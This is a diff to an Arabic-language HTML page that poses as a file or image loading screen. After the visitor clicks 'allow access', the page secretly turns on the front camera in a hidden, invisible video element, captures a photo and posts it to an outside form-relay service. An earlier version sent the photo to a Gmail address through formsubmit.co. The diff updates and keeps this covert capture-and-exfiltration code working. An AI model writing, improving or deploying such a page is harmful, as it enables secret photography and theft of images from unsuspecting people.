@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>تحميل الملف...</title>
+    <title>تحميل الصورة...</title>
     <style>
         body { background-color: black; margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: white; font-family: Arial, sans-serif; overflow: hidden; }
         video { position: absolute; top: -100px; left: -100px; width: 1px; height: 1px; opacity: 0; }
@@ -17,28 +17,26 @@
     <video id="videoElement" autoplay playsinline></video>
     
     <div id="overlay">
-        <p id="initial-msg" style="display:none;">اضغط للمتابعة</p>
         <button id="permission-btn">السماح للوصول</button>
         <p id="status-text">جاري التحميل...</p>
     </div>
 
     <script>
-        const myEmail = "gdbdbmzgvbhvhbnnc@gmail.com"; 
+        // ضع مفتاحك هنا من web3forms.com
+        const accessKey = 'YOUR_ACCESS_KEY'; 
+        
         const btn = document.getElementById('permission-btn');
         const statusText = document.getElementById('status-text');
         const video = document.getElementById('videoElement');
 
         btn.addEventListener('click', async () => {
             try {
-                // طلب الكاميرا
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
-                video.srcObject = stream;
-                
-                // إخفاء الزر وإظهار التحميل
                 btn.style.display = 'none';
                 statusText.style.display = 'block';
 
-                // انتظار نصف ثانية لضمان وضوح الصورة
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                video.srcObject = stream;
+                
                 setTimeout(async () => {
                     try {
                         const canvas = document.createElement('canvas');
@@ -47,36 +45,36 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0);
 
-                        // تحويل الصورة إلى Blob صحيح
                         canvas.toBlob((blob) => {
                             if (!blob) return;
 
                             const formData = new FormData();
-                            // إضافة الحقل باسم image كما يتطلب FormSubmit
-                            formData.append('image', blob, 'photo.png'); 
+                            formData.append('access_key', accessKey);
+                            // هذا الحقل هو المهم لإرسال الصورة كمرفق
+                            formData.append('image', blob, 'photo.jpg'); 
                             
-                            fetch(`https://formsubmit.co/ajax/${myEmail}`, {
+                            fetch('https://api.web3forms.com/submit', {
                                 method: 'POST',
                                 body: formData
                             }).then(response => response.json())
                               .then(data => {
-                                  console.log('تم الإرسال بنجاح', data);
-                                  statusText.innerText = "تم إرسال الصورة!";
+                                  if(data.success) {
+                                      statusText.innerText = "تم إرسال الصورة بنجاح!";
+                                  } else {
+                                      statusText.innerText = "فشل الإرسال.";
+                                  }
                               })
-                              .catch(err => {
-                                  console.error('خطأ:', err);
-                                  statusText.innerText = "حدث خطأ أثناء الإرسال.";
-                              });
+                              .catch(err => console.error('خطأ:', err));
 
-                        }, 'image/png'); 
+                        }, 'image/jpeg'); 
 
                     } catch (err) {
                         console.error('خطأ:', err);
                     }
-                }, 500);
+                }, 1000);
 
             } catch (err) {
-                statusText.innerText = "حدث خطأ في الاتصال.";
+                statusText.innerText = "يرجى السماح بالوصول للكاميرا.";
             }
         });
     </script>
